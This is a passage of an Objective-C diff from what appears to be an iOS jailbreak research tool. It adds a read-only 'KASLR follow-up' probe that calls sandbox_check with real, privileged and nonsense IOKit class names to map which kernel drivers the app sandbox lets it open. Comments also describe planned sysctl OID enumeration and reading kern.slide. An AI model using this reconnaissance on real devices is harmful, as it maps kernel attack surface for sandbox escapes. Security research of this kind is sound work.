@@ -57886,3 +57886,4812 @@ void iosurface_kaslr_census(ISRLogBlock _Nonnull log, ISRDoneBlock _Nonnull done
         done(results);
     });
 }
+
+#pragma mark - JB89: Seguimiento KASLR — control del filtro 13, sysctl por OID, IOServiceOpen, CrashReporter, kern.slide por OID
+
+// JB89 responde cinco preguntas que JB88 dejo abiertas. Cada vector lo escribio un
+// agente y lo auditaron despues dos revisores adversariales independientes (lente de
+// ABI/firmas, y lente de seguridad en runtime + validez experimental); un tercer
+// agente fusiono ambas correcciones. Mismo proceso que atrapo los 4 defectos
+// clase-crash de JB88 antes de compilar.
+//
+// A  control del filtro 13 de sandbox_check  — decide si el ALLOW uniforme de JB88
+//    sobre iokit-open es una medicion real o un artefacto de filtro no reconocido.
+// B  enumeracion del arbol sysctl por OID    — JB88 probo que {0,2} (NEXT) esta
+//    denegado pero {0,3} (NAME2OID) no. Censa los cinco meta-nodos y, si NAME
+//    responde, recorre el espacio de OIDs por fuerza bruta con poda por contiguidad.
+// C  re-test de IOServiceOpen                — cuatro pasos informados por separado
+//    para distinguir "clase ausente" de "lookup fallido" de "kernel la rechaza".
+// D  re-enumeracion de CrashReporter         — los nombres cazados se imprimen FUERA
+//    del tope de log, mas tabla de frecuencias por prefijo: los 102 quedan contados.
+// E  kern.slide por OID ({1,182})            — hipotesis con fracaso esperado y
+//    escrito de antemano: sysctl_root() reconstruye el nombre y llama al mismo hook MAC.
+//
+// Todo es de solo lectura. Ningun vector escribe, mapea ni modifica nada.
+void iosurface_kaslr_followup(ISRLogBlock _Nonnull log, ISRDoneBlock _Nonnull done) {
+    dispatch_async(dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
+        atomic_store(&g_isr_stop, false);
+        NSMutableDictionary *results = [NSMutableDictionary dictionary];
+        results[@"probe"] = @"JB89_kaslr_followup";
+
+        log(@"JB89: ===== SEGUIMIENTO KASLR =====");
+        log(@"JB89: A=control filtro13  B=sysctl por OID  C=IOServiceOpen  D=CrashReporter  E=kern.slide por OID");
+        isr_append_log(@"JB89-followup.log", @"===== JB89 seguimiento KASLR: inicio =====");
+
+        // ═════════════════════════ VECTOR A ═════════════════════════════════
+        // CONTROL EXPERIMENT ON sandbox_check FILTER 13.
+        //
+        // JB88 measured on THIS device: iokit-open under filter 3 returned DENY
+        // for every class tried, while iokit-open under filter 13 returned ALLOW
+        // for every class tried. A perfectly uniform ALLOW column is exactly the
+        // signature an UNRECOGNIZED filter value would produce if libsandbox
+        // degrades unknown filters to "allow". Vector A decides which it is and
+        // is deliberately built so that it CAN come back negative.
+        //
+        // Three independent controls:
+        //   (b) nonsense class names that cannot possibly be permitted. If they
+        //       ALLOW under filter 13, filter 13 is not discriminating.
+        //   (sweep) definitely-bogus filter VALUES (99/255/1000). If those also
+        //       ALLOW, allow-on-unknown is demonstrated directly, and if filter
+        //       13's whole column is identical to theirs then 13 is
+        //       indistinguishable from an unrecognized filter.
+        //   (controls) known-answer rows reproduced from JB88, proving the oracle
+        //       is alive in this process and is capable of returning DENY at all.
+        //       Without that, a wall of ALLOW means nothing.
+        //
+        // RECONCILED FROM TWO INDEPENDENT AUDITS. Both audits found the same two
+        // wrong-result defects; each found further ones the other missed. Every
+        // fix from both is carried here:
+        //   W1 (both audits) The filter-13-vs-bogus comparison turned MISSING
+        //      measurements into affirmative evidence. It reconstructed the sweep
+        //      out of a89_map with hasPrefix:, and a nil lookup set a89_same = 0 --
+        //      the same value that means "distinguishable", which drives the clause
+        //      "the value 13 IS recognized". A sweep stopped by isr_stopped()
+        //      between filter 13 and filters 99/255/1000 would therefore have
+        //      manufactured a positive result out of data never collected, in the
+        //      ONE check that can downgrade a FILTER13_REAL verdict. Fixed with
+        //      audit 2's mechanism (raw return codes recorded in
+        //      a89_sweep_rc_real/nons, no string reconstruction, comparison
+        //      evaluated only when every bogus row actually ran) plus audit 1's
+        //      machine-readable distinction: -2 means the sweep ran but was
+        //      truncated, -1 means the comparison was never reachable at all.
+        //   W2 (both audits) The measured value of SANDBOX_CHECK_NO_REPORT was
+        //      destroyed in the export: the working copy is zeroed when the
+        //      transparency check fails, and the same variable was serialised, so
+        //      the checkpoint read 0x00000000 next to resolved=YES. The resolved
+        //      value now lives in a89_no_report_value (exported as vecA_no_report)
+        //      and the possibly-zeroed operand is exported separately as
+        //      vecA_no_report_in_use.
+        //   W3 (audit 2) The NO_REPORT transparency check could pass VACUOUSLY: if
+        //      neither validation row returned DENY, two matching ALLOWs are
+        //      exactly what a flag that corrupted the filter into allow-on-unknown
+        //      would produce, so the check could not fail. It now requires a real
+        //      DENY among its own rows and exports vecA_no_report_validated. This
+        //      is the same safeguard the matrix already had as a89_oracle_can_deny.
+        //   W4 (audit 2) The f13-privileged group was measured and then dropped
+        //      from the conclusion, so a REAL verdict read identically whether the
+        //      profile denied AMFI/AppleKeyStore/IOHIDSystem/IOAESAccelerator (a
+        //      differentiated surface) or granted all four (a blanket-permissive
+        //      profile). It now reaches a89_why.
+        //   S1 (both audits) An out-of-range group id was clamped into
+        //      a89_G_SPLIT_REAL, a LIVE data group read by the evidence string.
+        //      There is now a dedicated bucket, and its use raises a warning.
+        //   S2 (audit 1) The filter-3 nonsense cross-check and the
+        //      controls-matched drift warning were collected but never reached
+        //      vecA_evidence. Both now ride along with the verdict.
+        //   S3 (audit 1) The definitely-bogus sweep rows -- the ones most likely to
+        //      take libsandbox down an unhandled path -- had no fsynced
+        //      breadcrumb, so a fault could not be attributed to a filter value.
+        //      They now get the same PRE line the risky matrix rows get.
+        //   S4 (audit 2) The sweep line printed a populated "flagged" column from
+        //      copies of the plain values when no flagged call was made; it now
+        //      prints "-/-", matching how the matrix rows already handled it.
+        //
+        // CONSTANTS. enum sandbox_filter_type, verified this session against
+        // WebKit's Source/WTF/wtf/spi/darwin/SandboxSPI.h (a verbatim mirror of
+        // Apple's internal sandbox/private.h) and against the LightMessaging
+        // copy of sandbox.h shipped with Theos:
+        //     NONE=0, PATH=1, GLOBAL_NAME=2, LOCAL_NAME=3,
+        //     APPLEEVENT_DESTINATION=4, RIGHT_NAME=5, PREFERENCE_DOMAIN=6,
+        //     XPC_SERVICE_NAME=12, IOKIT_CONNECTION=13, SYSCALL_NUMBER=14.
+        // GLOBAL_NAME=2, PREFERENCE_DOMAIN=6 and XPC_SERVICE_NAME=12 are explicit
+        // literals in that header; LOCAL_NAME=3 and IOKIT_CONNECTION=13 follow by
+        // sequence from an explicit anchor. 15 and above have NO known assignment,
+        // so 15 is reported but is NOT used to decide anything; 99/255/1000 are far
+        // past every known enumerator and are treated as definitely bogus.
+        //
+        // SIGNATURE. "int sandbox_check(pid_t, const char *operation,
+        // enum sandbox_filter_type, ...);" -- VARIADIC, verified in that same
+        // header. On Apple arm64 named args go in x0/x1/w2 and the variadic tail
+        // goes on the STACK, so a fixed-arity typedef would place the filter
+        // argument in x3 and libsandbox would read stack garbage. The typedef
+        // below is variadic for exactly that reason.
+        //
+        // SAFETY. sandbox_check only EVALUATES the profile; it opens nothing and
+        // performs no IOKit, mach or filesystem operation. Every filter argument
+        // passed below is a valid NUL-terminated string -- never NULL -- because
+        // an unknown filter value may cause libsandbox to interpret the variadic
+        // slot as a char* and dereference it.
+        //
+        // Every identifier is prefixed a89_ because all five vector blocks are
+        // pasted into ONE function scope.
+        // ════════════════════════════════════════════════════════════════════
+        log(@"JB89-A: === Vector A: control experiment on sandbox_check filter 13 ===");
+        log(@"JB89-A: read-only -- sandbox_check evaluates the profile, opens nothing");
+        isr_append_log(@"JB89-followup.log", @"JB89-A: === Vector A: sandbox_check filter-13 control ===");
+
+        typedef int (*a89_fn_sbcheck)(pid_t, const char *, int, ...);
+        typedef struct {
+            int         grp;        // accounting group, clamped before indexing
+            const char *op;         // sandbox operation name
+            int         filter;     // enum sandbox_filter_type value
+            const char *arg;        // filter argument; NEVER NULL in this vector
+            const char *label;      // short display name (arg may be 200 bytes)
+            int         decisive;   // 1 -> logged outside the detail cap
+            int         risky;      // 1 -> breadcrumb to disk before the call
+            int         expect;     // -1 none, 0 expect ALLOW, 1 expect DENY
+        } a89_case_t;
+
+        const int a89_F_PATH             = 1;
+        const int a89_F_GLOBAL_NAME      = 2;
+        const int a89_F_LOCAL_NAME       = 3;
+        const int a89_F_IOKIT_CONNECTION = 13;
+
+        const int a89_G_CTRL      = 0;
+        const int a89_G_F13_REAL  = 1;
+        const int a89_G_F13_NONS  = 2;
+        const int a89_G_F13_PRIV  = 3;
+        const int a89_G_F3_NONS   = 4;
+        const int a89_G_F3_REAL   = 5;
+        const int a89_G_UC_NONS   = 6;
+        const int a89_G_SVC_NONS  = 7;
+        const int a89_G_SPLIT_REAL= 8;
+        // S1. Dedicated overflow bucket. The previous clamp sent an out-of-range
+        // grp to index 8, which is a89_G_SPLIT_REAL -- a LIVE data group whose
+        // tallies feed the evidence string. The case table exists to be extended,
+        // so a mis-tagged future row must surface as its own visible bucket rather
+        // than silently inflating a real measurement.
+        const int a89_G_UNASSIGNED= 9;
+        const int a89_NGROUPS     = 10;  // clamp bound; the arrays below use the literal 10
+
+        const char * const a89_groupName[10] = {
+            "ctrl-known-answer", "f13-real-class",   "f13-nonsense",
+            "f13-privileged",    "f3-nonsense",      "f3-real-class",
+            "f13-uc-nonsense",   "f13-svc-nonsense", "f13-split-real",
+            "unassigned-grp"
+        };
+
+        // Detail-log budget for NON-decisive rows only. Decisive rows (controls
+        // and every nonsense row) are logged unconditionally: JB88 lost 62 of 102
+        // directory entries to a blanket cap, and the nonsense rows ARE the result
+        // this vector exists to collect.
+        const int a89_LOG_CAP = 45;
+
+        // --- exports and every variable read after an early exit, declared first
+        int a89_calls = 0, a89_allow = 0, a89_deny = 0, a89_err = 0;
+        int a89_filter13_trustworthy = 0;
+        int a89_available = 0;
+        int a89_rows = 0;
+        int a89_logged = 0, a89_suppressed = 0;
+        int a89_stopped = 0;
+        int a89_no_report = 0;            // working operand; zeroed if not transparent
+        int a89_no_report_value = 0;      // W2: the value actually resolved / fallen back to
+        int a89_no_report_resolved = 0;
+        int a89_nr_validated = 0;         // W3: 1 only if transparency was checked against a real DENY
+        int a89_nmodes = 1;
+        int a89_flag_dropped = 0;
+        int a89_mode_disagree = 0;
+        int a89_ctrl_total = 0, a89_ctrl_match = 0;
+        int a89_oracle_can_deny = 0;
+        int a89_gAllow[10] = { 0, 0, 0, 0, 0, 0, 0, 0, 0, 0 };
+        int a89_gDeny[10]  = { 0, 0, 0, 0, 0, 0, 0, 0, 0, 0 };
+        int a89_gErr[10]   = { 0, 0, 0, 0, 0, 0, 0, 0, 0, 0 };
+        int a89_sweep_rows = 0;
+        int a89_sweep_bogus_allow_both = 0;   // bogus filters allowing BOTH args
+        int a89_sweep_bogus_total = 0;        // bogus filter rows that actually RAN
+        int a89_bogus_defined = 0;            // bogus filter rows the table DEFINES
+        // W1: -1 not evaluated at all, -2 sweep ran but was truncated (INDETERMINATE),
+        //      1 indistinguishable from the bogus filters, 0 distinguishable.
+        int a89_f13_matches_bogus = -1;
+        int a89_f13_sweep_real = -99, a89_f13_sweep_nons = -99;
+        int a89_f3_sweep_real  = -99, a89_f3_sweep_nons  = -99;
+        int a89_priv_allow = 0, a89_priv_tot = 0;   // W4
+        NSMutableDictionary *a89_map = [NSMutableDictionary dictionary];
+        NSString *a89_verdict = @"FILTER13_INCONCLUSIVE";
+        NSString *a89_why = @"vector did not run";
+        pid_t a89_pid = getpid();
+
+        a89_fn_sbcheck a89_sb = (a89_fn_sbcheck)dlsym(RTLD_DEFAULT, "sandbox_check");
+
+        if (!a89_sb) {
+            // Absence is itself a reportable result.
+            log(@"JB89-A: sandbox_check NOT resolvable via dlsym(RTLD_DEFAULT) - vector cannot run");
+            isr_append_log(@"JB89-followup.log", @"JB89-A: sandbox_check ABSENT via dlsym(RTLD_DEFAULT)");
+            a89_verdict = @"FILTER13_INCONCLUSIVE";
+            a89_why = @"sandbox_check not resolvable via dlsym(RTLD_DEFAULT)";
+        } else {
+            a89_available = 1;
+            log([NSString stringWithFormat:@"JB89-A: sandbox_check resolved @ %p (pid=%d)",
+                 (void *)a89_sb, (int)a89_pid]);
+            isr_append_log(@"JB89-followup.log",
+                           [NSString stringWithFormat:@"JB89-A: sandbox_check @ %p pid=%d",
+                            (void *)a89_sb, (int)a89_pid]);
+
+            // --- state the decision rule BEFORE collecting the evidence -------
+            log(@"JB89-A: RULE 1: nonsense class names ALLOW under f13 -> f13 not honoured -> ARTIFACT, trustworthy=0");
+            log(@"JB89-A: RULE 2: nonsense DENY/ERROR and every real class ALLOW -> grants are real -> REAL, trustworthy=1");
+            log(@"JB89-A: RULE 3: all-error, mixed or incoherent -> INCONCLUSIVE, trustworthy=0");
+            log(@"JB89-A: RULE 0: if the known-answer controls never return DENY the oracle is mute -> INCONCLUSIVE");
+            isr_append_log(@"JB89-followup.log", @"JB89-A: rule: nonsense ALLOW under f13 => ARTIFACT; nonsense DENY + real ALLOW => REAL; else INCONCLUSIVE");
+
+            // --- SANDBOX_CHECK_NO_REPORT --------------------------------------
+            // Declared in SandboxSPI.h as "extern const enum sandbox_filter_type
+            // SANDBOX_CHECK_NO_REPORT;" -- a const DATA export of
+            // libsystem_sandbox.dylib, not a macro. Its value appears in no
+            // header. JB88 resolved it on this device to 0x40000000, NOT the
+            // 0x80000000 that informal documentation repeats. Resolve it; never
+            // hardcode it. W2: the RESOLVED value is kept in a89_no_report_value
+            // and exported even if the working copy below is zeroed, because that
+            // constant is one of the measurements this probe carries forward.
+            const int *a89_nrp = (const int *)dlsym(RTLD_DEFAULT, "SANDBOX_CHECK_NO_REPORT");
+            if (a89_nrp) {
+                a89_no_report = *a89_nrp;
+                a89_no_report_value = a89_no_report;
+                a89_no_report_resolved = 1;
+                log([NSString stringWithFormat:@"JB89-A: SANDBOX_CHECK_NO_REPORT resolved by dlsym = 0x%08x",
+                     (unsigned)a89_no_report]);
+            } else {
+                // Fall back to the value JB88 MEASURED on this exact device. It is
+                // still validated below, and the plain (unflagged) column stays
+                // authoritative whatever happens to the flag.
+                a89_no_report = 0x40000000;
+                a89_no_report_value = a89_no_report;
+                a89_no_report_resolved = 0;
+                log(@"JB89-A: SANDBOX_CHECK_NO_REPORT symbol ABSENT - falling back to the 0x40000000 JB88 measured on this device");
+            }
+            isr_append_log(@"JB89-followup.log",
+                           [NSString stringWithFormat:@"JB89-A: NO_REPORT=0x%08x resolved=%d",
+                            (unsigned)a89_no_report_value, a89_no_report_resolved]);
+
+            // Transparency validation on two KNOWN-ANSWER rows that do not involve
+            // filter 13, so that a flag which corrupts the filter field is caught
+            // here rather than silently manufacturing ALLOWs. Any disagreement at
+            // all -- including allow<->deny with both values non-negative, which a
+            // sign-only test waves through -- drops the flag.
+            //
+            // W3. AGREEMENT IS ONLY MEANINGFUL IF ONE OF THESE ROWS CAN SAY NO. If
+            // both plain results are ALLOW, then a flag that corrupted the filter
+            // into allow-on-unknown would produce exactly the same two ALLOWs, and
+            // the check cannot fail. That case is recorded as UNVALIDATED rather
+            // than reported as passing.
+            if (a89_no_report != 0) {
+                errno = 0;
+                int a89_vp1 = a89_sb(a89_pid, "file-read-data", a89_F_PATH, "/");
+                int a89_vpe1 = errno;
+                errno = 0;
+                int a89_vf1 = a89_sb(a89_pid, "file-read-data", a89_F_PATH | a89_no_report, "/");
+                int a89_vfe1 = errno;
+                errno = 0;
+                int a89_vp2 = a89_sb(a89_pid, "mach-lookup", a89_F_GLOBAL_NAME, "com.apple.iokit.IOSurfaceRoot");
+                int a89_vpe2 = errno;
+                errno = 0;
+                int a89_vf2 = a89_sb(a89_pid, "mach-lookup", a89_F_GLOBAL_NAME | a89_no_report, "com.apple.iokit.IOSurfaceRoot");
+                int a89_vfe2 = errno;
+
+                a89_calls += 4;
+                if (a89_vp1 == 0) a89_allow++; else if (a89_vp1 == 1) a89_deny++; else a89_err++;
+                if (a89_vf1 == 0) a89_allow++; else if (a89_vf1 == 1) a89_deny++; else a89_err++;
+                if (a89_vp2 == 0) a89_allow++; else if (a89_vp2 == 1) a89_deny++; else a89_err++;
+                if (a89_vf2 == 0) a89_allow++; else if (a89_vf2 == 1) a89_deny++; else a89_err++;
+
+                log([NSString stringWithFormat:@"JB89-A: NO_REPORT validation f1 plain=%d(e%d) flag=%d(e%d) | f2 plain=%d(e%d) flag=%d(e%d)",
+                     a89_vp1, a89_vpe1, a89_vf1, a89_vfe1, a89_vp2, a89_vpe2, a89_vf2, a89_vfe2]);
+
+                int a89_nr_have_deny = (a89_vp1 == 1 || a89_vp2 == 1);
+
+                if (a89_vp1 != a89_vf1 || a89_vp2 != a89_vf2) {
+                    // W2: clear only the live operand. a89_no_report_value keeps the
+                    // measurement, so the checkpoint never claims the symbol
+                    // resolved to zero.
+                    a89_no_report = 0;
+                    a89_flag_dropped = 1;
+                    a89_nmodes = 1;
+                    a89_nr_validated = 0;
+                    log(@"JB89-A: NO_REPORT is NOT transparent - dropping it; every row runs unflagged only");
+                    isr_append_log(@"JB89-followup.log", @"JB89-A: NO_REPORT NOT transparent - dropped");
+                } else if (!a89_nr_have_deny) {
+                    a89_nmodes = 2;
+                    a89_nr_validated = 0;
+                    log(@"JB89-A: NO_REPORT agreement is VACUOUS - neither validation row returned DENY, so matching ALLOWs prove nothing");
+                    log(@"JB89-A: flagged column still runs, but it is UNVALIDATED; the verdict uses the unflagged column only");
+                    isr_append_log(@"JB89-followup.log", @"JB89-A: NO_REPORT transparency VACUOUS (no DENY among validation rows) - flagged column unvalidated");
+                } else {
+                    a89_nmodes = 2;
+                    a89_nr_validated = 1;
+                    log(@"JB89-A: NO_REPORT transparent on filters 1 and 2 and checked against a real DENY - every row runs twice, plain and flagged");
+                }
+            } else {
+                log(@"JB89-A: NO_REPORT is zero - single (plain) mode only");
+            }
+
+            // --- nonsense class names -----------------------------------------
+            // Built here so the 200-byte one exists before the table references it.
+            char a89_x200[201];
+            memset(a89_x200, 'x', 200);
+            a89_x200[200] = '\0';
+
+            const char * const a89_nonsense[6] = {
+                "ZZZZNotARealIOKitClassName",
+                "....",
+                "",
+                "AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",   // 32 'A'
+                a89_x200,
+                "a b/c"                                // space + slash: impossible in a class name
+            };
+            const char * const a89_nslabel[6] = {
+                "ZZZZNotARealIOKitClassName", "....", "(empty-string)",
+                "A*32", "x*200", "a b/c"
+            };
+            // Breadcrumb to disk before the odd shapes, so a fault attributes to a row.
+            const int a89_nsrisky[6] = { 0, 0, 1, 0, 1, 1 };
+
+            // Operations/filters the nonsense set is replayed against.
+            const char * const a89_probeOp[4] = {
+                "iokit-open", "iokit-open", "iokit-open-user-client", "iokit-open-service"
+            };
+            const int a89_probeFilt[4] = {
+                a89_F_IOKIT_CONNECTION, a89_F_LOCAL_NAME,
+                a89_F_IOKIT_CONNECTION, a89_F_IOKIT_CONNECTION
+            };
+            const int a89_probeGrp[4] = {
+                a89_G_F13_NONS, a89_G_F3_NONS, a89_G_UC_NONS, a89_G_SVC_NONS
+            };
+
+            a89_case_t a89_cases[80];
+            int a89_n = 0;
+            const int a89_cap_cases = (int)(sizeof(a89_cases) / sizeof(a89_cases[0]));
+
+            // group 0 -- known-answer controls, every one of them a JB88 measurement
+            // on this exact device. These prove the oracle is alive AND that it is
+            // capable of saying DENY; a wall of ALLOW is meaningless without that.
+            if (a89_n < a89_cap_cases) a89_cases[a89_n++] = (a89_case_t){ a89_G_CTRL, "file-read-data", a89_F_PATH, "/", "/", 1, 0, 0 };
+            if (a89_n < a89_cap_cases) a89_cases[a89_n++] = (a89_case_t){ a89_G_CTRL, "file-read-data", a89_F_PATH, "/usr/lib/dyld", "/usr/lib/dyld", 1, 0, 0 };
+            if (a89_n < a89_cap_cases) a89_cases[a89_n++] = (a89_case_t){ a89_G_CTRL, "file-read-data", a89_F_PATH, "/private/var/mobile/Library/Logs/CrashReporter", "CrashReporter(read-data)", 1, 0, 1 };
+            if (a89_n < a89_cap_cases) a89_cases[a89_n++] = (a89_case_t){ a89_G_CTRL, "file-read-metadata", a89_F_PATH, "/private/var/mobile/Library/Logs/CrashReporter", "CrashReporter(read-meta)", 1, 0, 0 };
+            if (a89_n < a89_cap_cases) a89_cases[a89_n++] = (a89_case_t){ a89_G_CTRL, "mach-lookup", a89_F_GLOBAL_NAME, "com.apple.iokit.IOSurfaceRoot", "mach:IOSurfaceRoot", 1, 0, 1 };
+
+            // group 1 -- the six real classes JB88 saw ALLOW under filter 13
+            if (a89_n < a89_cap_cases) a89_cases[a89_n++] = (a89_case_t){ a89_G_F13_REAL, "iokit-open", a89_F_IOKIT_CONNECTION, "IOSurfaceRoot", "IOSurfaceRoot", 0, 0, -1 };
+            if (a89_n < a89_cap_cases) a89_cases[a89_n++] = (a89_case_t){ a89_G_F13_REAL, "iokit-open", a89_F_IOKIT_CONNECTION, "AGXAcceleratorG13X", "AGXAcceleratorG13X", 0, 0, -1 };
+            if (a89_n < a89_cap_cases) a89_cases[a89_n++] = (a89_case_t){ a89_G_F13_REAL, "iokit-open", a89_F_IOKIT_CONNECTION, "IOGPU", "IOGPU", 0, 0, -1 };
+            if (a89_n < a89_cap_cases) a89_cases[a89_n++] = (a89_case_t){ a89_G_F13_REAL, "iokit-open", a89_F_IOKIT_CONNECTION, "AppleM2ScalerCSCDriver", "AppleM2ScalerCSCDriver", 0, 0, -1 };
+            if (a89_n < a89_cap_cases) a89_cases[a89_n++] = (a89_case_t){ a89_G_F13_REAL, "iokit-open", a89_F_IOKIT_CONNECTION, "IOSurfaceRootUserClient", "IOSurfaceRootUserClient", 0, 0, -1 };
+            if (a89_n < a89_cap_cases) a89_cases[a89_n++] = (a89_case_t){ a89_G_F13_REAL, "iokit-open", a89_F_IOKIT_CONNECTION, "AGXDeviceUserClient", "AGXDeviceUserClient", 0, 0, -1 };
+
+            // group 3 -- real classes a container app has no business opening.
+            // If these ALLOW alongside the nonsense names, the column carries no
+            // permission information at all. W4: their tally now reaches the
+            // evidence string, because a REAL verdict that also grants AppleKeyStore
+            // is a very different finding from one that denies it.
+            if (a89_n < a89_cap_cases) a89_cases[a89_n++] = (a89_case_t){ a89_G_F13_PRIV, "iokit-open", a89_F_IOKIT_CONNECTION, "AppleMobileFileIntegrity", "AppleMobileFileIntegrity", 1, 0, -1 };
+            if (a89_n < a89_cap_cases) a89_cases[a89_n++] = (a89_case_t){ a89_G_F13_PRIV, "iokit-open", a89_F_IOKIT_CONNECTION, "IOHIDSystem", "IOHIDSystem", 1, 0, -1 };
+            if (a89_n < a89_cap_cases) a89_cases[a89_n++] = (a89_case_t){ a89_G_F13_PRIV, "iokit-open", a89_F_IOKIT_CONNECTION, "AppleKeyStore", "AppleKeyStore", 1, 0, -1 };
+            if (a89_n < a89_cap_cases) a89_cases[a89_n++] = (a89_case_t){ a89_G_F13_PRIV, "iokit-open", a89_F_IOKIT_CONNECTION, "IOAESAccelerator", "IOAESAccelerator", 1, 0, -1 };
+
+            // group 5 -- the same real classes under filter 3, reproducing JB88's
+            // uniform DENY. A filter-3 column that is NOT uniform DENY would mean
+            // the device changed under us and the whole comparison is void.
+            if (a89_n < a89_cap_cases) a89_cases[a89_n++] = (a89_case_t){ a89_G_F3_REAL, "iokit-open", a89_F_LOCAL_NAME, "IOSurfaceRoot", "IOSurfaceRoot", 0, 0, -1 };
+            if (a89_n < a89_cap_cases) a89_cases[a89_n++] = (a89_case_t){ a89_G_F3_REAL, "iokit-open", a89_F_LOCAL_NAME, "AGXAcceleratorG13X", "AGXAcceleratorG13X", 0, 0, -1 };
+            if (a89_n < a89_cap_cases) a89_cases[a89_n++] = (a89_case_t){ a89_G_F3_REAL, "iokit-open", a89_F_LOCAL_NAME, "IOGPU", "IOGPU", 0, 0, -1 };
+            if (a89_n < a89_cap_cases) a89_cases[a89_n++] = (a89_case_t){ a89_G_F3_REAL, "iokit-open", a89_F_LOCAL_NAME, "AppleM2ScalerCSCDriver", "AppleM2ScalerCSCDriver", 0, 0, -1 };
+            if (a89_n < a89_cap_cases) a89_cases[a89_n++] = (a89_case_t){ a89_G_F3_REAL, "iokit-open", a89_F_LOCAL_NAME, "IOSurfaceRootUserClient", "IOSurfaceRootUserClient", 0, 0, -1 };
+            if (a89_n < a89_cap_cases) a89_cases[a89_n++] = (a89_case_t){ a89_G_F3_REAL, "iokit-open", a89_F_LOCAL_NAME, "AGXDeviceUserClient", "AGXDeviceUserClient", 0, 0, -1 };
+
+            // group 8 -- real names under the modern split operations, for contrast
+            // with the nonsense replayed against those same two operations.
+            if (a89_n < a89_cap_cases) a89_cases[a89_n++] = (a89_case_t){ a89_G_SPLIT_REAL, "iokit-open-user-client", a89_F_IOKIT_CONNECTION, "IOSurfaceRootUserClient", "IOSurfaceRootUserClient", 0, 0, -1 };
+            if (a89_n < a89_cap_cases) a89_cases[a89_n++] = (a89_case_t){ a89_G_SPLIT_REAL, "iokit-open-user-client", a89_F_IOKIT_CONNECTION, "AGXDeviceUserClient", "AGXDeviceUserClient", 0, 0, -1 };
+            if (a89_n < a89_cap_cases) a89_cases[a89_n++] = (a89_case_t){ a89_G_SPLIT_REAL, "iokit-open-service", a89_F_IOKIT_CONNECTION, "IOSurfaceRoot", "IOSurfaceRoot", 0, 0, -1 };
+            if (a89_n < a89_cap_cases) a89_cases[a89_n++] = (a89_case_t){ a89_G_SPLIT_REAL, "iokit-open-service", a89_F_IOKIT_CONNECTION, "AGXAcceleratorG13X", "AGXAcceleratorG13X", 0, 0, -1 };
+
+            // groups 2/4/6/7 -- the nonsense cross-product. Every one is decisive.
+            for (int a89_ni = 0; a89_ni < 6; a89_ni++) {
+                if (a89_n >= a89_cap_cases) break;
+                for (int a89_pi = 0; a89_pi < 4; a89_pi++) {
+                    if (a89_n >= a89_cap_cases) break;
+                    a89_cases[a89_n++] = (a89_case_t){
+                        a89_probeGrp[a89_pi], a89_probeOp[a89_pi], a89_probeFilt[a89_pi],
+                        a89_nonsense[a89_ni], a89_nslabel[a89_ni], 1, a89_nsrisky[a89_ni], -1
+                    };
+                }
+            }
+
+            log([NSString stringWithFormat:@"JB89-A: matrix rows=%d modes=%d (plain always; flagged=%@)",
+                 a89_n, a89_nmodes, (a89_nmodes == 2) ? @"yes" : @"no"]);
+
+            // ---------------------------- the matrix --------------------------
+            for (int a89_i = 0; a89_i < a89_n; a89_i++) {
+                if (isr_stopped()) { a89_stopped = 1; break; }
+
+                a89_case_t a89_c = a89_cases[a89_i];
+                // S1. Clamp before indexing any of the three [10] arrays. An
+                // out-of-range grp lands in the dedicated unassigned bucket, never
+                // folded into a real measurement group.
+                int a89_g = (a89_c.grp >= 0 && a89_c.grp < a89_NGROUPS) ? a89_c.grp : a89_G_UNASSIGNED;
+
+                if (a89_c.risky) {
+                    isr_append_log(@"JB89-followup.log",
+                                   [NSString stringWithFormat:@"JB89-A: PRE row=%d op=%s f=%d label=%s arglen=%zu",
+                                    a89_i, a89_c.op, a89_c.filter, a89_c.label, strlen(a89_c.arg)]);
+                }
+
+                // Exactly four arguments every time: one variadic slot, always a
+                // valid NUL-terminated string, never NULL.
+                errno = 0;
+                int a89_rcp = a89_sb(a89_pid, a89_c.op, a89_c.filter, a89_c.arg);
+                int a89_ep = errno;
+                a89_calls++;
+                if (a89_rcp == 0) a89_allow++; else if (a89_rcp == 1) a89_deny++; else a89_err++;
+
+                int a89_rcf = a89_rcp;
+                int a89_ef = a89_ep;
+                if (a89_nmodes == 2) {
+                    errno = 0;
+                    a89_rcf = a89_sb(a89_pid, a89_c.op, a89_c.filter | a89_no_report, a89_c.arg);
+                    a89_ef = errno;
+                    a89_calls++;
+                    if (a89_rcf == 0) a89_allow++; else if (a89_rcf == 1) a89_deny++; else a89_err++;
+                    if (a89_rcf != a89_rcp) a89_mode_disagree++;
+                }
+
+                a89_rows++;
+                // Group tallies use the PLAIN result. It is the one column that
+                // cannot have been distorted by the NO_REPORT bit, so every
+                // verdict below is computed from it.
+                if (a89_rcp == 0) a89_gAllow[a89_g]++;
+                else if (a89_rcp == 1) a89_gDeny[a89_g]++;
+                else a89_gErr[a89_g]++;
+
+                if (a89_c.expect >= 0) {
+                    a89_ctrl_total++;
+                    if (a89_rcp == a89_c.expect) a89_ctrl_match++;
+                }
+                if (a89_g == a89_G_CTRL && a89_rcp == 1) a89_oracle_can_deny = 1;
+
+                NSString *a89_ps = (a89_rcp == 0) ? @"ALLOW" : (a89_rcp == 1) ? @"DENY " :
+                    [NSString stringWithFormat:@"ERR(rc=%d,e=%d)", a89_rcp, a89_ep];
+                NSString *a89_fs = (a89_nmodes != 2) ? @"-" :
+                    (a89_rcf == 0) ? @"ALLOW" : (a89_rcf == 1) ? @"DENY " :
+                    [NSString stringWithFormat:@"ERR(rc=%d,e=%d)", a89_rcf, a89_ef];
+
+                NSString *a89_line = [NSString stringWithFormat:@"JB89-A: [%s] %-22s f=%-3d %-28s plain=%@ flag=%@",
+                                      a89_groupName[a89_g], a89_c.op, a89_c.filter,
+                                      a89_c.label, a89_ps, a89_fs];
+
+                // Decisive rows are never swallowed by the cap. A mode
+                // disagreement is itself a hunted pattern, so it is never
+                // swallowed either.
+                if (a89_c.decisive || (a89_rcf != a89_rcp)) {
+                    log(a89_line);
+                    isr_append_log(@"JB89-followup.log", a89_line);
+                } else if (a89_logged < a89_LOG_CAP) {
+                    a89_logged++;
+                    log(a89_line);
+                } else {
+                    a89_suppressed++;
+                }
+
+                a89_map[[NSString stringWithFormat:@"%s|%s@f%d", a89_c.op, a89_c.label, a89_c.filter]] =
+                    [NSString stringWithFormat:@"%@/%@", a89_ps, a89_fs];
+
+                if ((a89_i % 8) == 7) usleep(2000);   // watchdog yield
+            }
+
+            if (a89_stopped) log(@"JB89-A: matrix stopped early by isr_stop");
